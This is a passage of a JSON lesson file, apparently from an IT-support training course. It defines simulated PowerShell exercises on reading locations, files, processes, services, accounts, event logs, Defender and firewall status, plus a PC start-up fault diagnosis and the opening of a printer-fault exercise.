+  "safety": "sim",
+  "title": "Where am I in PowerShell?",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Read the current location with Get-Location",
+  "card": "Find the folder your PowerShell session is working in.",
+  "intro": "Find the folder your PowerShell session is working in.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "location",
+    "text": "Show the current location.",
+    "hint": "Get-Location",
+    "nudge": "PowerShell uses a descriptive command name for the current folder.",
+    "why": "Knowing the current location helps prevent commands acting on the wrong files.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Location",
+      "Shows C:\\Users\\analyst as the current path."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-Location"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-list",
+  "safety": "sim",
+  "title": "List files and folders",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Get-ChildItem to inspect a folder",
+  "card": "List what is in the current folder before opening a file.",
+  "intro": "List what is in the current folder before opening a file.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "list",
+    "text": "List the items in the current folder.",
+    "hint": "Get-ChildItem",
+    "nudge": "No path is needed when you want the current folder.",
+    "why": "Inspect the folder before changing anything in it.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-ChildItem",
+      "Lists ticket.txt."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-ChildItem"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-read",
+  "safety": "sim",
+  "title": "Read a file",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Get-Content to read a text file",
+  "card": "Read the support ticket from the PowerShell prompt.",
+  "intro": "Read the support ticket from the PowerShell prompt.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "read",
+    "text": "Print ticket.txt to the terminal.",
+    "hint": "Get-Content -Path ticket.txt",
+    "nudge": "Use -Path to name the file you want to read.",
+    "why": "Get-Content reads the contents of a file. It does not edit it.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Content -Path ticket.txt",
+      "Prints the ticket's three lines."
+     ]
+    ],
+    "check": {
+     "read": "C:/Users/analyst/ticket.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-make",
+  "safety": "sim",
+  "title": "Create a folder",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use New-Item to create a directory",
+  "card": "Keep the files for one support ticket together in a new place.",
+  "intro": "Create a folder to keep the work for this support ticket together.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "folder",
+    "text": "Create a folder named Notes.",
+    "hint": "New-Item -ItemType Directory -Name Notes",
+    "nudge": "New-Item needs the item type and the name.",
+    "why": "PowerShell uses one command for creating different kinds of items. -ItemType tells it what to create.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "New-Item -ItemType Directory -Name Notes",
+      "Creates the Notes folder."
+     ]
+    ],
+    "check": {
+     "exists": "C:/Users/analyst/Notes"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-network",
+  "safety": "sim",
+  "title": "Read network configuration",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Get-NetIPConfiguration to inspect network adapters",
+  "card": "Find the PC's IPv4 address and default gateway.",
+  "intro": "Find the PC's IPv4 address and default gateway.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "network",
+    "text": "Show the network configuration.",
+    "hint": "Get-NetIPConfiguration",
+    "nudge": "Use the cmdlet that reports Windows network adapter configuration.",
+    "why": "The address and gateway help you work out whether the PC is on the expected network.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-NetIPConfiguration",
+      "Shows IPv4 address 192.168.1.50 and gateway 192.168.1.1."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-NetIPConfiguration"
+     ]
+    }
+   }
+  ],
+  "ipconfig": "InterfaceAlias : Ethernet\nIPv4Address    : 192.168.1.50\nIPv4DefaultGateway : 192.168.1.1"
+ },
+ {
+  "id": "win-ps-search",
+  "safety": "sim",
+  "title": "Search a file",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Select-String to find matching lines",
+  "card": "Find the line in the ticket that reports the printer is offline.",
+  "intro": "Find the line in the ticket that reports the printer is offline.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "search",
+    "text": "Find the line containing offline in ticket.txt.",
+    "hint": "Select-String -Path ticket.txt -Pattern offline",
+    "nudge": "Select-String needs a path and a pattern to search for.",
+    "why": "It returns matching lines with useful context, rather than making you read the whole file.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Select-String -Path ticket.txt -Pattern offline",
+      "Returns only the line mentioning the offline printer."
+     ]
+    ],
+    "check": {
+     "selectString": {
+      "path": "C:/Users/analyst/ticket.txt",
+      "pattern": "offline"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-process",
+  "safety": "sim",
+  "title": "Inspect running processes",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Get-Process to inspect running applications",
+  "card": "Check which processes are running on this fictional workstation.",
+  "intro": "Check which processes are running on this fictional workstation.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "processes",
+    "text": "List the running processes.",
+    "hint": "Get-Process",
+    "nudge": "Use the cmdlet whose name describes the information you need.",
+    "why": "Security analysts and support staff inspect processes when troubleshooting or investigating suspicious activity.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Process",
+      "Lists a small, fixed set of simulated processes."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-Process"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-services",
+  "safety": "sim",
+  "title": "Inspect Windows services",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Get-Service to inspect service status",
+  "card": "Check the status of Windows services on the workstation.",
+  "intro": "Check the status of Windows services on the workstation.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "services",
+    "text": "List the services and their status.",
+    "hint": "Get-Service",
+    "nudge": "Services are managed separately from ordinary running applications.",
+    "why": "A service can be stopped or disabled even when the computer itself is running normally.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Service",
+      "Lists a small, fixed set of simulated services and statuses."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-Service"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-copy",
+  "safety": "sim",
+  "title": "Copy a file",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Copy-Item with -Path and -Destination",
+  "card": "Keep a copy of the support ticket in the Notes folder.",
+  "intro": "Keep a copy of the support ticket in the Notes folder.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   },
+   "C:/Users/analyst/Notes": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "copy",
+    "text": "Copy ticket.txt into Notes.",
+    "hint": "Copy-Item -Path ticket.txt -Destination Notes",
+    "nudge": "Name the source file and the destination folder.",
+    "why": "Copy-Item leaves the original in place and creates a second copy.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Copy-Item -Path ticket.txt -Destination Notes",
+      "Creates Notes\\ticket.txt and keeps the original."
+     ]
+    ],
+    "check": {
+     "exists": "C:/Users/analyst/Notes/ticket.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-rename",
+  "safety": "sim",
+  "title": "Rename a file",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Use Rename-Item with -NewName",
+  "card": "Rename the completed ticket from old.txt to done.txt.",
+  "intro": "Rename the completed ticket from old.txt to done.txt.",
+  "simplification": "A simulated PowerShell session with a small fictional file system. It does not run commands on your computer or query a real Windows machine.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/old.txt": {
+    "type": "file",
+    "content": "Finished ticket.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "rename",
+    "text": "Rename old.txt to done.txt.",
+    "hint": "Rename-Item -Path old.txt -NewName done.txt",
+    "nudge": "-Path is the existing name; -NewName is the replacement name.",
+    "why": "Rename-Item changes the name in the same folder. Check that the old name no longer exists.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Rename-Item -Path old.txt -NewName done.txt",
+      "The file is now named done.txt."
+     ]
+    ],
+    "check": {
+     "moved": {
+      "from": "C:/Users/analyst/old.txt",
+      "to": "C:/Users/analyst/done.txt"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-pipeline",
+  "safety": "sim",
+  "title": "Filter process information",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 7,
+  "skill": "Filter process objects by a property",
+  "card": "Keep only processes using more than 10 CPU seconds",
+  "intro": "PowerShell passes structured objects through its pipeline. Filter the CPU property instead of searching plain text.",
+  "simplification": "A simulated PowerShell pipeline over three fictional process objects. It is not querying a real PC, and the filter supports this teaching example only.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "filter",
+    "text": "Show only processes with CPU greater than 10.",
+    "hint": "Get-Process | Where-Object {$_.CPU -gt 10}",
+    "nudge": "Get-Process supplies process objects. Where-Object filters their CPU property.",
+    "why": "Unlike CMD's text output, PowerShell passes structured objects. Where-Object can inspect a property such as CPU and keep only matching objects.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Process | Where-Object {$_.CPU -gt 10}",
+      "Only explorer remains because its CPU value is greater than 10."
+     ]
+    ],
+    "check": {
+     "pipeline": {
+      "property": "CPU",
+      "operator": ">",
+      "value": 10
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-computer",
+  "safety": "sim",
+  "title": "Inspect the workstation",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Use Get-ComputerInfo to identify the Windows version and device",
+  "card": "Collect basic operating-system and device information before troubleshooting.",
+  "intro": "Collect basic operating-system and device information before troubleshooting.",
+  "simplification": "A deterministic PowerShell simulation with fictional workstation data. It does not query the learner's PC or run real Windows commands.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "computer",
+    "text": "Display the workstation's system information.",
+    "hint": "Get-ComputerInfo",
+    "nudge": "Choose the cmdlet that returns operating-system and computer details.",
+    "why": "A support technician records the device name, Windows edition and architecture before changing a system.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-ComputerInfo",
+      "Shows PC-04, Windows 11 Pro and 64-bit architecture."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-ComputerInfo"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-users",
+  "safety": "sim",
+  "title": "Review local accounts",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Use Get-LocalUser to inspect local Windows accounts",
+  "card": "Check which local accounts exist and whether they are enabled.",
+  "intro": "Check which local accounts exist and whether they are enabled.",
+  "simplification": "A deterministic PowerShell simulation with fictional workstation data. It does not query the learner's PC or run real Windows commands.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "users",
+    "text": "List the local user accounts.",
+    "hint": "Get-LocalUser",
+    "nudge": "Look for the cmdlet that lists local user accounts.",
+    "why": "Unexpected or enabled accounts can matter during support and security investigations.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-LocalUser",
+      "Lists the Administrator, analyst and disabled Guest accounts."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-LocalUser"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-events",
+  "safety": "sim",
+  "title": "Read Windows event logs",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Use Get-WinEvent to inspect recent System events",
+  "card": "Review a small set of recent system events as a first troubleshooting step.",
+  "intro": "Review a small set of recent system events as a first troubleshooting step.",
+  "simplification": "A deterministic PowerShell simulation with fictional workstation data. It does not query the learner's PC or run real Windows commands.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "events",
+    "text": "Show the five most recent System log events.",
+    "hint": "Get-WinEvent -LogName System -MaxEvents 5",
+    "nudge": "Choose the event-log cmdlet, then specify the log and number of records.",
+    "why": "Windows records service, driver and system events. Event logs help build a timeline when diagnosing faults.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-WinEvent -LogName System -MaxEvents 5",
+      "Returns five fictional System events with IDs and messages."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-WinEvent"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-defender",
+  "safety": "sim",
+  "title": "Check Microsoft Defender",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Use Get-MpComputerStatus to review antivirus protection",
+  "card": "Check whether the workstation's antivirus and real-time protection are enabled.",
+  "intro": "Check whether the workstation's antivirus and real-time protection are enabled.",
+  "simplification": "A deterministic PowerShell simulation with fictional workstation data. It does not query the learner's PC or run real Windows commands.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "defender",
+    "text": "Display the Microsoft Defender protection status.",
+    "hint": "Get-MpComputerStatus",
+    "nudge": "Use the Defender status cmdlet, not Get-Process.",
+    "why": "Security teams verify that protection is enabled rather than assuming the antivirus is healthy.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-MpComputerStatus",
+      "Shows antivirus, anti-spyware and real-time protection enabled."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-MpComputerStatus"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-firewall",
+  "safety": "sim",
+  "title": "Check Windows Firewall",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Use Get-NetFirewallProfile to inspect firewall profiles",
+  "card": "Review the Domain, Private and Public firewall profiles.",
+  "intro": "Review the Domain, Private and Public firewall profiles.",
+  "simplification": "A deterministic PowerShell simulation with fictional workstation data. It does not query the learner's PC or run real Windows commands.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "firewall",
+    "text": "Show the Windows Firewall profile status.",
+    "hint": "Get-NetFirewallProfile",
+    "nudge": "Use the NetSecurity cmdlet that returns firewall profiles.",
+    "why": "Firewall profiles apply different rules depending on the network type. Check them before troubleshooting connectivity or investigating exposure.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-NetFirewallProfile",
+      "Shows Domain, Private and Public profiles enabled in this simulation."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "Get-NetFirewallProfile"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-compare",
+  "title": "CMD or PowerShell?",
+  "kind": "cmd",
+  "shell": "powershell",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 7,
+  "skill": "Recognise how the same job looks in CMD and PowerShell",
+  "card": "Compare the two Windows shells. CMD commonly passes text between commands; PowerShell can pass structured objects and filter named properties through a pipeline.",
+  "intro": "Windows Terminal is the application that can open different shells. CMD is the older Command Prompt and uses commands such as dir, type and findstr. PowerShell uses cmdlets such as Get-ChildItem, Get-Content and Select-String. Common equivalents are dir ↔ Get-ChildItem (list items), type ↔ Get-Content (read a file), findstr ↔ Select-String (search text), and ipconfig ↔ Get-NetIPConfiguration (inspect networking). They solve similar jobs but are not always exact one-for-one replacements. The biggest difference: CMD commonly passes text between commands; PowerShell can pass structured objects with named properties, so another command can filter data such as a process's CPU value directly.",
+  "simplification": "This is a guided comparison using a deterministic PowerShell simulator and fictional process data. The CMD equivalents are explained but are not executed in this comparison exercise. Neither shell accesses the learner's computer.",
+  "safety": "sim",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "Printer offline\nScanner ready\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "pipeline",
+    "text": "Run the PowerShell process filter. Then compare it with the CMD approach described above: PowerShell filters a CPU property on process objects; CMD tools generally filter text output.",
+    "hint": "Get-Process | Where-Object {$_.CPU -gt 10}",
+    "nudge": "Get-Process supplies the process objects. Where-Object keeps only objects whose CPU property is greater than 10.",
+    "why": "The pipeline passes structured process objects, not just printed text. Where-Object can inspect the CPU property directly. In CMD, you would typically filter command output as text with a tool such as findstr, which does not give you the same property-aware object pipeline.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "Get-Process | Where-Object {$_.CPU -gt 10}",
+      "Only explorer remains because its CPU value is above 10. Compare this property-based filter with CMD's text-oriented findstr."
+     ]
+    ],
+    "check": {
+     "pipeline": {
+      "property": "CPU",
+      "operator": ">",
+      "value": 10
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "no-picture",
+  "kind": "pcfault",
+  "stage": "diagnose",
+  "lesson": "computer-anatomy",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 6,
+  "title": "No picture: find the faulty part",
+  "card": "Power on, fans spin, screen stays black",
+  "skill": "Use what a computer is telling you to choose which part to check first",
+  "intro": "Reception's PC was moved to a new desk this morning. It powers on, but the monitor stays black. Read the clues, then choose which part you would check.",
+  "simplification": "Simplified: one desktop with a single fault. This board has four diagnostic lights (CPU, DRAM, VGA, BOOT). Many boards have them, but their names, colours and order vary by manufacturer, and others use beep codes or a two-digit code display instead. Always check the motherboard manual. Never open a case while it is plugged in.",
+  "clues": [
+   {
+    "id": "power",
+    "label": "Power light",
+    "state": "on",
+    "text": "On. The PSU is delivering power."
+   },
+   {
+    "id": "fans",
+    "label": "Fans",
+    "state": "on",
+    "text": "Spinning, from the moment the button is pressed."
+   },
+   {
+    "id": "monitor",
+    "label": "Monitor",
+    "state": "warn",
+    "text": "\"No signal\". The monitor is on and its cable is in the graphics card."
+   },
+   {
+    "id": "debug",
+    "label": "Diagnostic lights",
+    "state": "bad",
+    "text": "DRAM stays lit. The board stopped at its memory check.",
+    "lights": [
+     [
+      "CPU",
+      "off"
+     ],
+     [
+      "DRAM",
+      "on"
+     ],
+     [
+      "VGA",
+      "off"
+     ],
+     [
+      "BOOT",
+      "off"
+     ]
+    ]
+   }
+  ],
+  "fault": "ram",
+  "checks": {
+   "ram": {
+    "found": true,
+    "title": "Found it: a memory stick has lifted",
+    "text": "The right-hand stick's latch is open and the module has lifted out of its slot. The move jolted it loose. With no working memory, the board cannot finish its start-up checks, so it never sends a picture.",
+    "fix": "Switch off at the wall, touch the case to discharge static, open both latches, push the stick straight down until the latches click shut, then power on. The DRAM light goes out and the monitor shows the start-up screen."
+   },
+   "psu": {
+    "text": "Fans spin and the power light is on, so the PSU is delivering power. Checking it finds nothing wrong."
+   },
+   "gpu": {
+    "text": "It is seated and its power cable is in. The VGA light is off: the board stopped before it reached the graphics check."
+   },
+   "ports": {
+    "text": "The monitor cable is firmly in the graphics card's output, and the monitor is on the right input. A sensible first check, but the DRAM light points inside the case."
+   },
+   "cpu": {
+    "text": "The CPU light is off, so the board got past its processor check. The cooler is tight. Nothing to fix here."
+   },
+   "motherboard": {
+    "text": "The board is working: it is the part reporting the fault, through its DRAM light. Replacing it would be guesswork."
+   },
+   "storage": {
+    "text": "Storage is not needed to show a picture. The firmware's start-up screen appears before any drive is read."
+   },
+   "cooling": {
+    "text": "The fans spin. An overheating machine starts and then shuts down; it does not stay black from the first second."
+   },
+   "nic": {
+    "text": "The network adapter has nothing to do with the display. The picture comes from the graphics output."
+   },
+   "case": {
+    "text": "The case holds the parts. It cannot stop a picture on its own."
+   }
+  }
+ },
+ {
+  "id": "power-on",
+  "kind": "pcpower",
+  "lesson": "computer-anatomy",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 6,
+  "title": "Press power: what each part does at start-up",
+  "card": "Unplug one part, press power, read the signs",
+  "skill": "Link each start-up symptom to the part that causes it",
+  "intro": "Disconnect one part, press power, and watch what the computer does. Each part fails in its own way, and the diagnostic lights say where start-up stopped.",
+  "simplification": "Simplified: one desktop with a dedicated graphics card and four diagnostic lights (CPU, DRAM, VGA, BOOT). Real boards check in this order and stop at the first failure, but names, colours and timings vary, and some boards use beep codes or a two-digit display instead. Some systems also use the processor's own graphics when there is no card. Always switch off at the wall before touching anything inside a case.",
+  "toggles": [
+   {
+    "id": "psu",
+    "label": "Main power cable",
+    "where": "PSU to motherboard, 24-pin",
+    "pin": "psu"
+   },
+   {
+    "id": "cpuPower",
+    "label": "CPU power cable",
+    "where": "PSU to the board beside the processor, 8-pin",
+    "pin": "cpu"
+   },
+   {
+    "id": "ram",
+    "label": "Memory",
+    "where": "Both sticks seated, latches closed",
+    "pin": "ram"
+   },
+   {
+    "id": "gpuPower",
+    "label": "Graphics card power",
+    "where": "PSU to the graphics card",
+    "pin": "gpu"
+   },
+   {
+    "id": "storage",
+    "label": "SSD",
+    "where": "The drive with Windows on it",
+    "pin": "storage"
+   },
+   {
+    "id": "monitor",
+    "label": "Monitor cable",
+    "where": "Outside the case, into the graphics card"
+   }
+  ],
+  "tasks": [
+   {
+    "id": "normal",
+    "text": "Press power with everything connected and see a normal start.",
+    "why": "Each check passes in turn: CPU, memory, graphics, then a boot drive. Then Windows loads."
+   },
+   {
+    "id": "dram",
+    "text": "Make the DRAM light stay on.",
+    "why": "No memory, no start-up checks completed, no picture. The same symptom as the No picture fault."
+   },
+   {
+    "id": "cable",
+    "text": "Get \"No signal\" with every diagnostic light off.",
+    "why": "All lights off means the computer passed its checks. The fault is outside the case: the monitor cable."
+   },
+   {
+    "id": "noboot",
+    "text": "Get a picture, but no Windows.",
+    "why": "The firmware screen needs no drive. A missing or failed SSD shows up after the picture, as \"no bootable device\"."
+   }
+  ]
+ },
+ {
+  "id": "printer-faults",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "lesson": "computer-anatomy",
+  "stage": "diagnose",
+  "title": "The print room queue",
+  "skill": "Diagnose printer faults from the symptom: drum, fuser, toner, driver, spooler and print heads",
+  "card": "Lines, smudges, symbols and a queue that won't move",
+  "intro": "Monday morning at Ashgrove Library (fictional): seven printer tickets and the front desk printer's status page. Work out what's wrong with each.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Service desk queue and printer status page",
+   "text": "SERVICE DESK QUEUE (extract)\nClient: Ashgrove Library (fictional), Mon 30 Nov 2026\nSimplified: real tickets carry more fields; these show what matters here.\n\nPR-101  Front desk MFP (laser)\n        \"Every page has the same thin black line down the left side,\n        top to bottom, in the same place.\"\nPR-102  Front desk MFP (laser)\n        \"Printed letters smudge when I run my thumb over them.\n        Toner comes off on my hand.\"\nPR-103  Office PC-07\n        \"Pages come out full of text like %!PS-Adobe-3.0 and long\n        strings of code. It started after the printer was re-added\n        this morning.\"\nPR-104  Front desk MFP (laser)\n        \"Every page is evenly pale, top to bottom.\"\nPR-105  All staff\n        \"Nothing prints. The server's print queue shows 14 jobs and the\n        top one has said 'Error - Printing' since 08:12.\"\nPR-106  Children's room inkjet\n        \"Text has thin white gaps running through it, as if lines\n        are missing.\"\nPR-107  Front desk MFP (laser)\n        \"A borrower picked up someone else's printed membership form\n        from the output tray.\"\n\nPRINTER STATUS PAGE: Front desk MFP\n  Model:           FL-4200 laser multifunction (fictional)\n  Language:        PCL 6 only\n  Toner (black):   3%\n  Drum unit:       41,200 pages (rated 50,000)\n  Fuser unit:      198,400 pages (rated 200,000)\n  Message:         Replace maintenance kit soon\n  Connection:      Ethernet, 192.0.2.55\n  Secure print:    off"
+  },
+  "steps": [
+   {
+    "type": "choice",
